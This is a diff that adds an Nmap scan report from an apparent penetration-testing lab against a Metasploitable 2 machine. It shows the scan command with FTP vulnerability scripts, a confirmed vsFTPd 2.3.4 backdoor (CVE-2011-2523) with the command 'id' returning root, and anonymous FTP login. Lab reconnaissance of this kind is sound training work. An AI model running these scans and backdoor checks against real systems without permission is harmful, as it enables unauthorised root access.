@@ -1,0 +1,24 @@
+# Nmap 7.98 scan initiated Sat Jan 10 04:10:13 2026 as: /usr/lib/nmap/nmap --privileged --script=ftp-anon,ftp-bounce,ftp-libopie,ftp-proftpd-backdoor,ftp-vsftpd-backdoor,ftp-vuln-cve2010-4221 -p 21 -oN /home/kali/pentest-metasploitable2/recon/nmap_ftp.txt 192.168.81.129
+Nmap scan report for 192.168.81.129
+Host is up (0.00067s latency).
+
+PORT   STATE SERVICE
+21/tcp open  ftp
+| ftp-vsftpd-backdoor: 
+|   VULNERABLE:
+|   vsFTPd version 2.3.4 backdoor
+|     State: VULNERABLE (Exploitable)
+|     IDs:  BID:48539  CVE:CVE-2011-2523
+|       vsFTPd version 2.3.4 backdoor, this was reported on 2011-07-04.
+|     Disclosure date: 2011-07-03
+|     Exploit results:
+|       Shell command: id
+|       Results: uid=0(root) gid=0(root)
+|     References:
+|       https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/unix/ftp/vsftpd_234_backdoor.rb
+|       http://scarybeastsecurity.blogspot.com/2011/07/alert-vsftpd-download-backdoored.html
+|       https://www.securityfocus.com/bid/48539
+|_      https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2011-2523
+|_ftp-anon: Anonymous FTP login allowed (FTP code 230)
+
+# Nmap done at Sat Jan 10 04:10:17 2026 -- 1 IP address (1 host up) scanned in 3.77 seconds
